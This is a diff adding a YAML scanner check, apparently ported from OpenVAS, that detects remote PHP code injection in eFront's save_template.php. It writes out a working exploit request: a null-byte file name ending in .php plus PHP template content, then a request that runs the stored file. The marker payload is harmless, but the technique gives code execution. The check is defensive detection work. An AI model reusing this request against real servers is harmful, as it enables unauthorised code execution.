@@ -1,0 +1,106 @@
+# eFront — remote code injection in editor/tiny_mce/plugins/save_template/save_template.php
+#
+# save_template.php writes the templateContent parameter to content/editor_templates/<templateName> without
+# restricting the file name or content: a name ended by a null byte and a .php extension stores PHP code that
+# the server then runs when the file is requested.
+#
+# Detection (QoD 97, intrusive: one small file is written under content/editor_templates/):
+# under /efront and the web root, POST <dir>/editor/tiny_mce/plugins/save_template/save_template.php with
+# templateName=noctis<random>.php%00 and templateContent=<?php print 'NOCTIS'.(A*B); ?> (A, B random); the
+# save must answer 200, then GET <dir>/content/editor_templates/noctis<random>.php must return NOCTIS<A*B>.
+# Only a server that runs the PHP computes the product, so a server that stores and reflects the source
+# (which contains the factors, not their product) is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_efront_50391.nasl (GPL-2.0-only); same two requests, with a
+# computed marker instead of a fixed string. The other flaws listed for this product (SQL injection,
+# authentication bypass, other upload) are not covered: the source only sends this request.
+# The created file cannot be removed by the scan; its name is in the finding.
+uid: fab83fce-60bb-4100-b993-e577f6b86488
+name: "eFront save_template.php remote PHP code injection"
+description: |
+  The save_template.php script of the eFront TinyMCE editor plugin writes the templateContent parameter to a
+  file named by the templateName parameter under content/editor_templates/, without restricting the name or
+  the content, which gives remote PHP code execution.
+
+  This check stores a small PHP file whose output is the product of two random numbers, then requests it. The
+  issue is reported when the reply holds the product, which only a server running the PHP can compute. The
+  file is left on the target and its path is given in the finding so it can be deleted.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [efront, code-injection, file-write, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_efront_50391.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/50391"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let file = "noctis" + rand_hex(6) + ".php";
+      let body = "templateName=" + file + "%00&templateContent=<?php print 'NOCTIS'.(" + a + "*" + b + "); ?>";
+      #{ want: "NOCTIS" + (a * b), file: file, body: body, len: body.len() }
+
+  - id: init-save
+    action: set_var
+    var_name: save
+    var_value: {banner: ""}
+    loop:
+      var: dir
+      over: ["/efront", ""]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: save-template
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/editor/tiny_mce/plugins/save_template/save_template.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Length: {{sc.len}}\r\nContent-Type: application/x-www-form-urlencoded\r\nConnection: close\r\n\r\n{{sc.body}}"
+    timeout_secs: 10
+    store_as: save
+
+  - id: saved
+    action: script
+    store_as: sv
+    code: |
+      #{ ok: type_of(save.banner) == "string" && ereg("^HTTP/1\\.[01] 200", save.banner) }
+
+  - id: run-file
+    action: http_request
+    method: GET
+    path: "{{dir}}/content/editor_templates/{{sc.file}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "sv.ok"
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: sv.ok && run.status == 200 && type_of(run.body) == "string" && stridx(run.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "eFront save_template.php remote PHP code injection"
+        description: "A request to save_template.php stored a PHP file under content/editor_templates/, and requesting it returned the product of two random numbers computed by the server: remote PHP code can be written and run. The test file noctis<random>.php was left on the target and must be deleted."
+        remediation: "Upgrade eFront to a release that fixes save_template.php, or remove the plugin, and delete the leftover file under content/editor_templates/."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/editor/tiny_mce/plugins/save_template/save_template.php stored {{sc.file}}, and GET {{dir}}/content/editor_templates/{{sc.file}} returned {{sc.want}}"
+      stop: true
